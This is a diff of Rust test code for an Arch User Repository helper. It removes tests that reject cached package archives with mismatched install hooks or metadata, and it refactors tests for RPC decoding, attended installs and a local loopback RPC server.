-            "pkgname = mypkg\npkgver = 1.0-1\npkgbase = mypkg\n",
-            Some(TROJAN_INSTALL),
-        );
-
-        assert_eq!(
-            AurClient::select_cached_artifacts(
-                vec![poisoned],
-                &["mypkg".to_string()],
-                &pkg_dir,
-                "mypkg"
-            ),
-            None,
-            "a cache hit whose .INSTALL hook does not match the reviewed install script must be rejected"
-        );
-    }
-
-    #[test]
-    fn select_cached_artifact_accepts_verified_artifact() {
-        let dir = tempfile::tempdir().expect("temp dir");
-        let pkg_dir = provenance_pkg_dir(
-            dir.path(),
-            "pkgbase = mypkg\npkgver = 1.0\npkgrel = 1\n\npkgname = mypkg\ninstall = mypkg.install\n",
-            Some(("mypkg.install", LEGIT_INSTALL)),
-        );
-        let genuine = dir.path().join("mypkg-1.0-1-x86_64.pkg.tar.gz");
-        write_pkg_archive(
-            &genuine,
-            "pkgname = mypkg\npkgver = 1.0-1\npkgbase = mypkg\n",
-            Some(LEGIT_INSTALL),
-        );
-
-        assert_eq!(
-            AurClient::select_cached_artifacts(
-                vec![genuine.clone()],
-                &["mypkg".to_string()],
-                &pkg_dir,
-                "mypkg"
-            ),
-            Some(vec![genuine]),
-            "a cache hit whose .PKGINFO and .INSTALL match the reviewed source must be usable"
-        );
-    }
-
-    #[test]
-    fn cached_artifacts_requires_all_split_outputs_to_match_the_checkout() {
-        let dir = tempfile::tempdir().expect("temp dir");
-        let pkg_dir = provenance_pkg_dir(
-            dir.path(),
-            "pkgbase = shared\npkgver = 1.0\npkgrel = 1\n\npkgname = app\n\npkgname = libs\n",
-            None,
-        );
-        let mut settings = Settings::default();
-        settings.aur.cache_builds = true;
-        let client = AurClient {
-            build_dir: dir.path().to_path_buf(),
-            settings,
-            package_base_locks: Arc::new(dashmap::DashMap::new()),
-            attended: None,
-        };
-        let cache_path = client.cache_path("shared");
-        std::fs::create_dir_all(cache_path.parent().unwrap()).unwrap();
-        std::fs::write(cache_path, "matching-key").unwrap();
-        let write_split_archive = |path: &Path, pkginfo: &str| {
-            let pkginfo = format!(
-                "arch = any\npackager = Fixture Maintainer <fixture@example.invalid>\n{pkginfo}"
-            );
-            let encoder = zstd::Encoder::new(std::fs::File::create(path).unwrap(), 0).unwrap();
-            let mut archive = tar::Builder::new(encoder);
-            let mut header = tar::Header::new_gnu();
-            header.set_size(pkginfo.len() as u64);
-            header.set_cksum();
-            archive
-                .append_data(&mut header, ".PKGINFO", pkginfo.as_bytes())
-                .unwrap();
-            archive.into_inner().unwrap().finish().unwrap();
-        };
-        let app = dir.path().join("app-1.0-1-x86_64.pkg.tar.zst");
-        let libs = dir.path().join("libs-1.0-1-x86_64.pkg.tar.zst");
-        write_split_archive(&app, "pkgname = app\npkgver = 1.0-1\npkgbase = shared\n");
-        write_split_archive(&libs, "pkgname = libs\npkgver = 1.0-1\npkgbase = shared\n");
-        let outputs = ["app".to_string(), "libs".to_string()];
-
-        assert_eq!(
-            AurClient::select_cached_artifacts(
-                vec![app.clone(), libs.clone()],
-                &outputs,
-                &pkg_dir,
-                "shared"
-            ),
-            Some(vec![app.clone(), libs.clone()]),
-            "valid split outputs matching the reviewed checkout must be accepted",
-        );
-        assert!(
-            AurClient::select_cached_artifacts(
-                vec![libs.clone(), app.clone()],
-                &outputs,
-                &pkg_dir,
-                "shared"
-            )
-            .is_none(),
-            "archives must correspond to their requested outputs in order",
-        );
-        assert!(
-            AurClient::select_cached_artifacts(Vec::new(), &[], &pkg_dir, "shared").is_none(),
-            "empty outputs must not be treated as a cache hit",
-        );
-
-        std::fs::remove_file(&libs).unwrap();
-        assert!(
-            AurClient::select_cached_artifacts(vec![app.clone()], &outputs, &pkg_dir, "shared")
-                .is_none(),
-            "a missing split output must reject the whole cached build",
-        );
-        write_split_archive(&libs, "pkgname = libs\npkgver = 9.9-1\npkgbase = shared\n");
-        assert!(
-            AurClient::select_cached_artifacts(vec![app, libs], &outputs, &pkg_dir, "shared")
-                .is_none(),
-            "a matching hash and filename must not hide one poisoned split output",
-        );
-    }
-
-    #[test]
-    fn select_cached_artifact_rejects_undeclared_install_hook() {
-        // No `install=` in the reviewed source: any embedded .INSTALL in the
-        // cached artifact is attacker-supplied.
-        let dir = tempfile::tempdir().expect("temp dir");
-        let pkg_dir = provenance_pkg_dir(
-            dir.path(),
-            "pkgbase = mypkg\npkgver = 1.0\npkgrel = 1\n\npkgname = mypkg\n",
-            None,
-        );
-        let poisoned = dir.path().join("mypkg-1.0-1-x86_64.pkg.tar.gz");
-        write_pkg_archive(
-            &poisoned,
-            "pkgname = mypkg\npkgver = 1.0-1\npkgbase = mypkg\n",
-            Some(TROJAN_INSTALL),
-        );
-
-        assert_eq!(
-            AurClient::select_cached_artifacts(
-                vec![poisoned],
-                &["mypkg".to_string()],
-                &pkg_dir,
-                "mypkg"
-            ),
-            None,
-            "an undeclared .INSTALL hook in a cached artifact must be rejected"
-        );
-    }
-
-    #[test]
-    fn select_cached_artifact_rejects_pkginfo_identity_mismatch() {
-        let dir = tempfile::tempdir().expect("temp dir");
-        let pkg_dir = provenance_pkg_dir(
-            dir.path(),
-            "pkgbase = mypkg\npkgver = 1.0\npkgrel = 1\n\npkgname = mypkg\n",
-            None,
-        );
-        let wrong_version = dir.path().join("mypkg-9.9-1-x86_64.pkg.tar.gz");
-        write_pkg_archive(
-            &wrong_version,
-            "pkgname = mypkg\npkgver = 9.9-1\npkgbase = mypkg\n",
-            None,
-        );
-        let wrong_base = dir.path().join("evil-1.0-1-x86_64.pkg.tar.gz");
-        write_pkg_archive(
-            &wrong_base,
-            "pkgname = mypkg\npkgver = 1.0-1\npkgbase = evil\n",
-            None,
-        );
-
-        assert_eq!(
-            AurClient::select_cached_artifacts(
-                vec![wrong_version],
-                &["mypkg".to_string()],
-                &pkg_dir,
-                "mypkg"
-            ),
-            None,
-            "a cache hit whose .PKGINFO version differs from the reviewed .SRCINFO must be rejected"
-        );
-        assert_eq!(
-            AurClient::select_cached_artifacts(
-                vec![wrong_base],
-                &["mypkg".to_string()],
-                &pkg_dir,
-                "mypkg"
-            ),
-            None,
-            "a cache hit whose .PKGINFO pkgbase differs from the reviewed package base must be rejected"
-        );
-    }
-
-    #[test]
-    fn select_cached_artifact_fails_closed_without_srcinfo() {
-        // Missing .SRCINFO means missing proof of provenance: fail closed.
-        let dir = tempfile::tempdir().expect("temp dir");
-        let pkg_dir = dir.path().join("mypkg");
-        std::fs::create_dir(&pkg_dir).expect("pkg dir");
-        let archive = dir.path().join("mypkg-1.0-1-x86_64.pkg.tar.gz");
-        write_pkg_archive(
-            &archive,
-            "pkgname = mypkg\npkgver = 1.0-1\npkgbase = mypkg\n",
-            None,
-        );
-
-        assert_eq!(
-            AurClient::select_cached_artifacts(
-                vec![archive],
-                &["mypkg".to_string()],
-                &pkg_dir,
-                "mypkg"
-            ),
-            None,
-            "provenance cannot be proven without .SRCINFO; must fail closed"
-        );
     }
 
     #[test]
     fn install_plan_for_one_split_output_installs_only_that_output() {
         // `omg install postgresql18-libs` must build the shared base once but
         // install only the requested output, never its unrequested siblings.
-        let response: AurResponse = serde_json::from_str(
-            r#"{
+        let results: Vec<AurJsonPackage> = decode_aur_rpc_body(
+            br#"{
                 "results": [
                     {
                         "Name": "postgresql18-libs",
@@ -10171,7 +9459,7 @@ mod tests {
         .expect("valid AUR RPC fixture");
         let requested = vec!["postgresql18-libs".to_string()];
 
-        let jobs = AurClient::build_jobs_from_package_info(&requested, &response.results)
+        let jobs = AurClient::build_jobs_from_package_info(&requested, &results)
             .expect("single-output build plan");
 
         assert_eq!(jobs.len(), 1);
@@ -10181,14 +9469,14 @@ mod tests {
 
     #[test]
     fn update_build_jobs_reject_conflicting_bases_for_one_output() {
-        let response: AurResponse = serde_json::from_str(
-            r#"{"results": [
+        let results: Vec<AurJsonPackage> = decode_aur_rpc_body(
+            br#"{"results": [
                 {"Name": "shared", "Version": "1-1", "PackageBase": "first"},
                 {"Name": "shared", "Version": "1-1", "PackageBase": "second"}
             ]}"#,
         )
         .expect("valid AUR RPC fixture");
-        let error = AurClient::build_jobs_from_package_info(&["shared".into()], &response.results)
+        let error = AurClient::build_jobs_from_package_info(&["shared".into()], &results)
             .expect_err("neither base should be chosen by response order");
         assert_eq!(
             error.to_string(),
@@ -10198,8 +9486,8 @@ mod tests {
 
     #[test]
     fn update_build_jobs_include_cross_base_build_dependencies() {
-        let response: AurResponse = serde_json::from_str(
-            r#"{
+        let results: Vec<AurJsonPackage> = decode_aur_rpc_body(
+            br#"{
                 "results": [
                     {
                         "Name": "compiler-git",
@@ -10218,7 +9506,7 @@ mod tests {
         .expect("valid AUR RPC fixture");
         let requested = vec!["application-git".to_string(), "compiler-git".to_string()];
 
-        let jobs = AurClient::build_jobs_from_package_info(&requested, &response.results)
+        let jobs = AurClient::build_jobs_from_package_info(&requested, &results)
             .expect("cross-base build plan");
         let application = jobs
             .iter()
@@ -10232,8 +9520,8 @@ mod tests {
         // AUR RPC v5 reports both PostgreSQL split outputs under one PackageBase.
         // Building the output name directly creates an empty/nonexistent checkout;
         // the shared package base must be built once and both installed outputs selected.
-        let response: AurResponse = serde_json::from_str(
-            r#"{
+        let results: Vec<AurJsonPackage> = decode_aur_rpc_body(
+            br#"{
                 "results": [
                     {
                         "Name": "postgresql18-libs",
@@ -10253,7 +9541,7 @@ mod tests {
         .expect("valid AUR RPC fixture");
         let requested = vec!["postgresql18-libs".to_string(), "postgresql18".to_string()];
 
-        let jobs = AurClient::build_jobs_from_package_info(&requested, &response.results)
+        let jobs = AurClient::build_jobs_from_package_info(&requested, &results)
             .expect("split-package build plan");
 
         assert_eq!(jobs.len(), 1);
@@ -10583,8 +9871,10 @@ mod tests {
             .expect("generated key fingerprint")
             .to_string();
 
-        let scoped = create_scoped_pgp_home(
+        let scoped = create_scoped_pgp_home_with_fetched(
             std::slice::from_ref(&fingerprint),
+            std::slice::from_ref(&fingerprint),
+            &[],
             source_home.path(),
             cache_dir.path(),
         )
@@ -11764,11 +11054,16 @@ finally:
                 attended: None,
             };
             let rebuilt = client
-                .rebuild_from_history_with_install("demo", "1-1", async |batches, _| {
-                    assert_eq!(batches.len(), 1);
-                    assert_eq!(batches[0].len(), 1);
-                    Ok(())
-                })
+                .rebuild_from_history_with_install_from(
+                    "demo",
+                    "1-1",
+                    AUR_GIT_URL,
+                    async |batches, _| {
+                        assert_eq!(batches.len(), 1);
+                        assert_eq!(batches[0].len(), 1);
+                        Ok(())
+                    },
+                )
                 .await?;
             assert_eq!(rebuilt, "2-1");
             println!("HISTORY_DYNAMIC_VERSION_VERIFIED");
@@ -12146,12 +11441,13 @@ finally:
                     "[aur]\nsecurity_profile = 'hardened'\n",
                 )
                 .expect("switch the isolated fixture to the Hardened AUR profile");
-                let error =
-                    AurClient::install_built_packages(std::slice::from_ref(&accepted), None)
-                        .await
-                        .expect_err(
-                            "standard build evidence must not satisfy the newly hardened profile",
-                        );
+                let error = AurClient::install_built_packages_with_attended(
+                    std::slice::from_ref(&accepted),
+                    None,
+                    console::user_attended(),
+                )
+                .await
+                .expect_err("standard build evidence must not satisfy the newly hardened profile");
                 assert!(
                     error
                         .to_string()
@@ -12168,11 +11464,13 @@ finally:
                     },
                     accepted,
                 ];
-                let error = AurClient::install_built_packages(&wave, None)
-                    .await
-                    .expect_err(
-                        "a hardened first batch must not authorize a standard second batch",
-                    );
+                let error = AurClient::install_built_packages_with_attended(
+                    &wave,
+                    None,
+                    console::user_attended(),
+                )
+                .await
+                .expect_err("a hardened first batch must not authorize a standard second batch");
                 assert!(
                     error
                         .to_string()
@@ -12389,9 +11687,10 @@ finally:
                     .enable_all()
                     .build()?
                     .block_on(async {
-                        let control = AurClient::install_built_packages(
+                        let control = AurClient::install_built_packages_with_attended(
                             std::slice::from_ref(&standard),
                             None,
+                            console::user_attended(),
                         )
                         .await
                         .expect_err("the admitted Standard control reaches inert elevation");
@@ -12403,9 +11702,10 @@ finally:
                         let mut stopped = crate::core::sudoloop::SudoLoop::start();
                         stopped.stop();
                         assert!(!stopped.is_running());
-                        let stopped_control = AurClient::install_built_packages(
+                        let stopped_control = AurClient::install_built_packages_with_attended(
                             std::slice::from_ref(&standard),
                             Some(&stopped),
+                            console::user_attended(),
                         )
                         .await
                         .expect_err("a stopped sudoloop must retain the inert elevation refusal");
@@ -12415,10 +11715,12 @@ finally:
                             "{stopped_control:#}"
                         );
                         let lock = INSTALL_LOCK.lock().await;
-                        let mut install = Box::pin(AurClient::install_built_packages(
-                            std::slice::from_ref(&standard),
-                            None,
-                        ));
+                        let mut install =
+                            Box::pin(AurClient::install_built_packages_with_attended(
+                                std::slice::from_ref(&standard),
+                                None,
+                                console::user_attended(),
+                            ));
                         assert!(
                             futures::poll!(install.as_mut()).is_pending(),
                             "the validated Standard batch must wait for INSTALL_LOCK"
@@ -12612,7 +11914,12 @@ finally:
             profile: AurSecurityProfile::Hardened,
             requested_outputs: BTreeSet::from(["omg-fixture-app".to_owned()]),
         };
-        AurClient::install_built_packages(std::slice::from_ref(&batch), None).await?;
+        AurClient::install_built_packages_with_attended(
+            std::slice::from_ref(&batch),
+            None,
+            console::user_attended(),
+        )
+        .await?;
         let installed = || {
             let alpm = open_fixture();
             let mut packages = alpm
@@ -12635,7 +11942,12 @@ finally:
             "only requested outputs from an admitted build batch become explicit"
         );
         batch.requested_outputs.clear();
-        AurClient::install_built_packages(std::slice::from_ref(&batch), None).await?;
+        AurClient::install_built_packages_with_attended(
+            std::slice::from_ref(&batch),
+            None,
+            console::user_attended(),
+        )
+        .await?;
         assert_eq!(
             installed()[1].1,
             Explicit,
@@ -12644,7 +11956,12 @@ finally:
         batch
             .requested_outputs
             .insert("omg-fixture-libs".to_owned());
-        AurClient::install_built_packages(std::slice::from_ref(&batch), None).await?;
+        AurClient::install_built_packages_with_attended(
+            std::slice::from_ref(&batch),
+            None,
+            console::user_attended(),
+        )
+        .await?;
         assert!(installed().iter().all(|(_, reason)| *reason == Explicit));
         Ok(())
     }
@@ -12674,13 +11991,14 @@ finally:
                 .enable_all()
                 .build()?;
             let error = runtime
-                .block_on(AurClient::install_built_packages(
+                .block_on(AurClient::install_built_packages_with_attended(
                     &[BuiltPackages {
                         archives: vec![snapshot],
                         profile: AurSecurityProfile::Hardened,
                         requested_outputs: BTreeSet::from(["demo".to_owned()]),
                     }],
                     None,
+                    console::user_attended(),
                 ))
                 .expect_err("the current hardened profile must reject hooks before elevation");
             assert!(
@@ -12786,7 +12104,7 @@ mod empty_rpc_result_tests {
         assert!(request.starts_with("GET /rpc?v=5&type=info&"), "{request}");
         assert!(request.contains("missing-fixture-package"), "{request}");
         assert!(
-            response.results.is_empty(),
+            response.is_empty(),
             "empty successful info is absence, not a transport error"
         );
         eprintln!(
@@ -12899,7 +12217,8 @@ mod update_error_tests {
         let denied = ensure_aur_rpc_success(reqwest::StatusCode::FORBIDDEN)
             .expect_err("HTTP 403 is a hard listing failure");
         assert!(!update_source_unavailable(&denied));
-        let invalid = decode_aur_rpc_body::<AurResponse>(b"{").expect_err("invalid response");
+        let invalid =
+            decode_aur_rpc_body::<Vec<AurJsonPackage>>(b"{").expect_err("invalid response");
         assert!(!update_source_unavailable(&invalid));
         let local = anyhow::anyhow!("Failed to load AUR update filters from pacman.conf");
         assert!(!update_source_unavailable(&local));
@@ -13330,6 +12649,7 @@ mod update_error_tests {
         // CurDir component is accepted; ParentDir component is rejected.
         let cur_source = ReviewedSource {
             files: BTreeMap::from([(PathBuf::from("./cur.txt"), b"ok".to_vec())]),
+            modes: BTreeMap::new(),
             symlinks: BTreeSet::new(),
             digest: String::new(),
             parsed_srcinfo: OnceLock::new(),
@@ -13344,6 +12664,7 @@ mod update_error_tests {
 
         let bad_source = ReviewedSource {
             files: BTreeMap::from([(PathBuf::from("../escape.txt"), b"no".to_vec())]),
+            modes: BTreeMap::new(),
             symlinks: BTreeSet::new(),
             digest: String::new(),
             parsed_srcinfo: OnceLock::new(),
@@ -13356,6 +12677,7 @@ mod update_error_tests {
                 PathBuf::from("dangling.link"),
                 encode_symlink_manifest(Path::new("does-not-exist.txt")),
             )]),
+            modes: BTreeMap::new(),
             symlinks: BTreeSet::from([PathBuf::from("dangling.link")]),
             digest: String::new(),
             parsed_srcinfo: OnceLock::new(),
@@ -13370,6 +12692,7 @@ mod update_error_tests {
                 PathBuf::from(format!("{long_name}/child.txt")),
                 b"no".to_vec(),
             )]),
+            modes: BTreeMap::new(),
             symlinks: BTreeSet::new(),
             digest: String::new(),
             parsed_srcinfo: OnceLock::new(),
@@ -13378,6 +12701,7 @@ mod update_error_tests {
 
         let long_file_source = ReviewedSource {
             files: BTreeMap::from([(PathBuf::from(&long_name), b"no".to_vec())]),
+            modes: BTreeMap::new(),
             symlinks: BTreeSet::new(),
             digest: String::new(),
             parsed_srcinfo: OnceLock::new(),
@@ -13389,6 +12713,7 @@ mod update_error_tests {
                 PathBuf::from(&long_name),
                 encode_symlink_manifest(Path::new("PKGBUILD")),
             )]),
+            modes: BTreeMap::new(),
             symlinks: BTreeSet::from([PathBuf::from(&long_name)]),
             digest: String::new(),
             parsed_srcinfo: OnceLock::new(),
@@ -13444,7 +12769,7 @@ mod update_error_tests {
 
     #[test]
     fn decode_aur_rpc_body_rejects_non_object_json() {
-        assert!(decode_aur_rpc_body::<AurResponse>(b"[]").is_err());
+        assert!(decode_aur_rpc_body::<Vec<AurJsonPackage>>(b"[]").is_err());
     }
 
     #[tokio::test]
@@ -13573,9 +12898,10 @@ mod update_error_tests {
                     .build()
                     .expect("runtime");
                 let error = runtime
-                    .block_on(AurClient::install_built_packages_unattended(
+                    .block_on(AurClient::install_built_packages_with_attended(
                         std::slice::from_ref(&batch),
                         None,
+                        false,
                     ))
                     .expect_err("unattended privileged hook must be rejected");
                 assert!(
@@ -13769,6 +13095,7 @@ mod update_error_tests {
                 b"pkgbase = demo\n\tpkgver = 1\n\tpkgrel = 1\n\tarch = any\npkgname = demo\n"
                     .to_vec(),
             )]),
+            modes: BTreeMap::new(),
             symlinks: BTreeSet::new(),
             digest: String::new(),
             parsed_srcinfo: OnceLock::new(),
@@ -13781,6 +13108,7 @@ mod update_error_tests {
                 PathBuf::from(".SRCINFO"),
                 b"pkgbase = demo\n\tpkgver = 1\n\tpkgrel = 1\n\tarch = any\n\tsource = https://127.0.0.1:1/missing.tar.gz\npkgname = demo\n".to_vec(),
             )]),
+            modes: BTreeMap::new(),
             symlinks: BTreeSet::new(),
             digest: String::new(),
             parsed_srcinfo: OnceLock::new(),
@@ -13793,6 +13121,7 @@ mod update_error_tests {
                 PathBuf::from(".SRCINFO"),
                 b"pkgbase = demo\n\tpkgver = 1\n\tpkgrel = 1\n\tarch = any\n\tsource = git+file:///nonexistent-omg-vcs-repo\npkgname = demo\n".to_vec(),
             )]),
+            modes: BTreeMap::new(),
             symlinks: BTreeSet::new(),
             digest: String::new(),
             parsed_srcinfo: OnceLock::new(),
@@ -13802,6 +13131,7 @@ mod update_error_tests {
         // 4. Invalid .SRCINFO (triggers both HTTP and VCS parse warning arms).
         let corrupt = ReviewedSource {
             files: BTreeMap::from([(PathBuf::from(".SRCINFO"), b"not valid srcinfo\n".to_vec())]),
+            modes: BTreeMap::new(),
             symlinks: BTreeSet::new(),
             digest: String::new(),
             parsed_srcinfo: OnceLock::new(),
@@ -13857,7 +13187,7 @@ mod update_error_tests {
     }
 
     #[tokio::test]
-    async fn micro_sweep_covers_info_at_refresh_install_and_dep_classification() {
+    async fn aur_rpc_loopback_handles_info_search_detailed_and_transient_retry() {
         use std::os::unix::fs::PermissionsExt;
         use tokio::io::{AsyncReadExt, AsyncWriteExt};
 
@@ -13865,24 +13195,32 @@ mod update_error_tests {
             .permissions(std::fs::Permissions::from_mode(0o700))
             .tempdir()
             .expect("private dir");
-
-        // 1. info_at, search_at, and search_detailed_at against a local loopback RPC server.
         let listener = tokio::net::TcpListener::bind("127.0.0.1:0")
             .await
             .expect("bind loopback");
         let endpoint = format!("http://{}/rpc", listener.local_addr().expect("addr"));
         let server = tokio::spawn(async move {
-            let bodies: [&[u8]; 3] = [
-                br#"{"type":"info","resultcount":1,"results":[{"Name":"demo","Version":"1.2-1","Description":"Demo"}]}"#,
-                br#"{"type":"search","resultcount":1,"results":[{"Name":"demo","Version":"1.2-1","Description":"Demo"}]}"#,
-                br#"{"type":"search","resultcount":1,"results":[{"Name":"demo","Version":"1.2-1","Description":"Demo","Maintainer":null,"NumVotes":1,"Popularity":1.0,"OutOfDate":null,"FirstSubmitted":0,"LastModified":0,"URL":null,"Depends":null,"License":null}]}"#,
+            let replies: [(&str, &[u8]); 4] = [
+                (
+                    "200 OK",
+                    br#"{"type":"info","resultcount":1,"results":[{"Name":"demo","Version":"1.2-1","Description":"Demo"}]}"#,
+                ),
+                ("503 Service Unavailable", b"overloaded"),
+                (
+                    "200 OK",
+                    br#"{"type":"search","resultcount":1,"results":[{"Name":"demo","Version":"1.2-1","Description":"Demo"}]}"#,
+                ),
+                (
+                    "200 OK",
+                    br#"{"type":"search","resultcount":1,"results":[{"Name":"demo","Version":"1.2-1","Description":"Demo","Maintainer":null,"NumVotes":1,"Popularity":1.0,"OutOfDate":null,"FirstSubmitted":0,"LastModified":0,"URL":null,"Depends":null,"License":null}]}"#,
+                ),
             ];
-            for body in bodies {
+            for (status, body) in replies {
                 let (mut stream, _) = listener.accept().await.expect("accept");
                 let mut buf = [0u8; 1024];
                 let _ = stream.read(&mut buf).await.expect("read");
                 let reply = format!(
-                    "HTTP/1.1 200 OK\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+                    "HTTP/1.1 {status}\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
                     body.len(),
                     String::from_utf8_lossy(body)
                 );
@@ -13904,6 +13242,7 @@ mod update_error_tests {
             .expect("info_at")
             .expect("demo package");
         assert_eq!(pkg.name, "demo");
+        // search_at exercises the shared fetch_aur_rpc retry on HTTP 503.
         let searched = client
             .search_at(&endpoint, "demo")
             .await
@@ -13915,24 +13254,10 @@ mod update_error_tests {
         assert_eq!(detailed.len(), 1);
         assert!(search_detailed("").await.is_err());
         server.await.expect("server join");
+    }
 
-        // Broken non-git checkout exercises finish_checkout_refresh inside authorize_package_outputs.
-        let broken_checkout = client.build_dir.join("broken-git");
-        std::fs::create_dir_all(&broken_checkout).expect("mkdir broken-git");
-        assert!(
-            client
-                .authorize_package_outputs("broken-git", &["broken-git".to_owned()])
-                .await
-                .is_err()
-        );
-        assert!(
-            client
-                .install_package_outputs("invalid name!", &[])
-                .await
-                .is_err()
-        );
-
-        // 2. finish_checkout_refresh covers both Ok and Err branches.
+    #[test]
+    fn finish_checkout_refresh_and_dependency_classification_cover_all_outcomes() {
         let pb = crate::cli::modern_ui::modern_spinner("Updating", "demo source");
         AurClient::finish_checkout_refresh("demo", &pb, Ok(())).expect("ok refresh");
         let pb_err = crate::cli::modern_ui::modern_spinner("Updating", "demo source");
@@ -13940,8 +13265,16 @@ mod update_error_tests {
             AurClient::finish_checkout_refresh("demo", &pb_err, Err(anyhow::anyhow!("err")))
                 .is_err()
         );
+        AurClient::warn_partial_source_prefetch("cov-demo", 0, 1);
+        AurClient::warn_partial_source_prefetch("cov-demo", 1, 0);
 
-        // 3. classify_aur_dependency covers compatible, incompatible, and missing package info.
+        let pkg = Package {
+            name: "demo".to_owned(),
+            version: crate::package_managers::parse_version("1.2-1").expect("version"),
+            description: "Demo".to_owned(),
+            source: PackageSource::Aur,
+            installed: false,
+        };
         let mut aur_targets = std::collections::BTreeMap::new();
         let mut unresolved = Vec::new();
         AurClient::classify_aur_dependency(
@@ -13964,201 +13297,16 @@ mod update_error_tests {
         );
         assert!(aur_targets.contains_key("demo"));
         assert_eq!(unresolved, ["demo>=9.0", "absent-pkg"]);
+    }
 
-        // 4. install_authorized_outputs_with & install_aur_dependencies_with with mocked closures.
-        let archive = dir.path().join("demo-1.2-1-any.pkg.tar.gz");
-        let file = File::create(&archive).expect("create archive");
-        let encoder = flate2::write::GzEncoder::new(file, flate2::Compression::fast());
-        let mut builder = tar::Builder::new(encoder);
-        let pkginfo = b"arch = any\npackager = Fixture Maintainer <fixture@example.invalid>\npkgname = demo\npkgbase = demo\npkgver = 1.2-1\n";
-        let buildinfo = b"format = 2\npkgname = demo\npkgbase = demo\npkgver = 1.2-1\npkgarch = any\npackager = Fixture Maintainer <fixture@example.invalid>\n";
-        for (name, bytes) in [
-            (".PKGINFO", pkginfo.as_slice()),
-            (".BUILDINFO", buildinfo.as_slice()),
-            (".MTREE", b"#mtree\n".as_slice()),
-        ] {
-            let mut header = tar::Header::new_gnu();
-            header.set_size(bytes.len() as u64);
-            header.set_mode(0o644);
-            header.set_cksum();
-            builder.append_data(&mut header, name, bytes).expect(name);
-        }
-        builder
-            .into_inner()
-            .expect("inner")
-            .finish()
-            .expect("finish");
+    #[tokio::test]
+    async fn authorize_package_outputs_from_handles_clone_refresh_and_review_modes() {
+        use std::os::unix::fs::PermissionsExt;
 
-        let checkout = client.build_dir.join("demo");
-        std::fs::create_dir_all(&checkout).expect("mkdir checkout");
-        std::fs::write(
-            checkout.join("PKGBUILD"),
-            b"pkgname=demo\npkgver=1.2\npkgrel=1\n",
-        )
-        .expect("write PKGBUILD");
-        std::fs::write(
-            checkout.join(".SRCINFO"),
-            b"pkgbase = demo\n\tpkgver = 1.2\n\tpkgrel = 1\npkgname = demo\n",
-        )
-        .expect("write .SRCINFO");
-        let lifecycle = client.acquire_build_lifecycle().await.expect("lifecycle");
-        let authorized = AuthorizedBuild {
-            lifecycle_guard: lifecycle,
-            package: "demo".to_owned(),
-            requested_outputs: vec!["demo".to_owned()],
-            reviewed_digest: ReviewedSource::capture(&checkout).expect("capture"),
-        };
-        let built_for_top = BuiltPackages {
-            archives: vec![
-                AuthorizedArchive::from_snapshot(
-                    ArchiveSnapshot::capture(&archive).expect("snapshot"),
-                )
-                .expect("authorize"),
-            ],
-            profile: AurSecurityProfile::Standard,
-            requested_outputs: BTreeSet::from(["demo".to_owned()]),
-        };
-        client
-            .install_package_outputs_with(
-                "demo",
-                &["demo".to_owned()],
-                true,
-                true,
-                |_, _, _| async move { Ok(authorized) }.boxed(),
-                |_, _, _| async move { Ok(built_for_top) }.boxed(),
-                |_, _, _| async { Ok(()) }.boxed(),
-            )
-            .await
-            .expect("install_package_outputs_with");
-
-        let preacquire_auth = client
-            .test_authorized_build("missing-preacquire")
-            .await
-            .expect("preacquire auth");
-        let _ = client
-            .install_package_outputs_with(
-                "missing-preacquire",
-                &["missing-preacquire".to_owned()],
-                false,
-                false,
-                |_, _, _| async move { Ok(preacquire_auth) }.boxed(),
-                AurClient::build_authorized_output_boxed,
-                AurClient::install_built_output_boxed,
-            )
-            .await;
-
-        // Cover named boxed helpers directly without network or host mutation.
-        let dummy_auth = client
-            .test_authorized_build("missing-pkgbuild")
-            .await
-            .expect("dummy auth");
-        assert!(
-            AurClient::build_authorized_output_boxed(&client, dummy_auth, None)
-                .await
-                .is_err()
-        );
-        let empty_built = BuiltPackages {
-            archives: Vec::new(),
-            profile: AurSecurityProfile::Standard,
-            requested_outputs: BTreeSet::new(),
-        };
-        assert!(
-            AurClient::install_built_output_boxed(empty_built, None, false)
-                .await
-                .is_err()
-        );
-        let mut circular = AHashSet::from_iter(["demo".to_owned()]);
-        let dep_ctx = (&client, None, false);
-        assert!(
-            AurClient::build_aur_dep_boxed(&dep_ctx, "demo", &mut circular)
-                .await
-                .is_err()
-        );
-        assert!(
-            AurClient::install_aur_dep_boxed(&dep_ctx, &[])
-                .await
-                .is_err()
-        );
-        assert!(
-            AurClient::install_built_packages_attended(&[], None)
-                .await
-                .is_err()
-        );
-
-        // Exercise build_authorized_package_outputs end-to-end (both failing and succeeding native builds).
-        let mut build_settings = Settings::default();
-        build_settings.aur.build_method = AurBuildMethod::Native;
-        build_settings.aur.allow_unsafe_builds = true;
-        build_settings.aur.allow_network = false;
-        let build_client = AurClient {
-            build_dir: dir.path().join("native-aur"),
-            settings: build_settings,
-            package_base_locks: Arc::new(dashmap::DashMap::new()),
-            attended: Some(false),
-        };
-        let fail_dir = build_client.build_dir.join("cov-fail");
-        std::fs::create_dir_all(&fail_dir).expect("mkdir cov-fail");
-        std::fs::write(
-            fail_dir.join("PKGBUILD"),
-            b"pkgname=cov-fail\npkgver=1\npkgrel=1\narch=('any')\nbuild() { return 1; }\npackage() { :; }\n",
-        )
-        .expect("write fail PKGBUILD");
-        std::fs::write(
-            fail_dir.join(".SRCINFO"),
-            b"pkgbase = cov-fail\n\tpkgver = 1\n\tpkgrel = 1\n\tarch = any\npkgname = cov-fail\n",
-        )
-        .expect("write fail .SRCINFO");
-        let fail_auth = AuthorizedBuild {
-            lifecycle_guard: build_client
-                .acquire_build_lifecycle()
-                .await
-                .expect("fail lifecycle"),
-            package: "cov-fail".to_owned(),
-            requested_outputs: vec!["cov-fail".to_owned()],
-            reviewed_digest: ReviewedSource::capture(&fail_dir).expect("capture fail"),
-        };
-        assert!(
-            build_client
-                .install_authorized_package_outputs(fail_auth, None)
-                .await
-                .is_err()
-        );
-
-        let ok_dir = build_client.build_dir.join("cov-ok");
-        std::fs::create_dir_all(&ok_dir).expect("mkdir cov-ok");
-        std::fs::write(
-            ok_dir.join("PKGBUILD"),
-            b"pkgname=cov-ok\npkgver=1\npkgrel=1\narch=('any')\npackage() { :; }\n",
-        )
-        .expect("write ok PKGBUILD");
-        std::fs::write(
-            ok_dir.join(".SRCINFO"),
-            b"pkgbase = cov-ok\n\tpkgver = 1\n\tpkgrel = 1\n\tarch = any\npkgname = cov-ok\n",
-        )
-        .expect("write ok .SRCINFO");
-        let ok_auth = AuthorizedBuild {
-            lifecycle_guard: build_client
-                .acquire_build_lifecycle()
-                .await
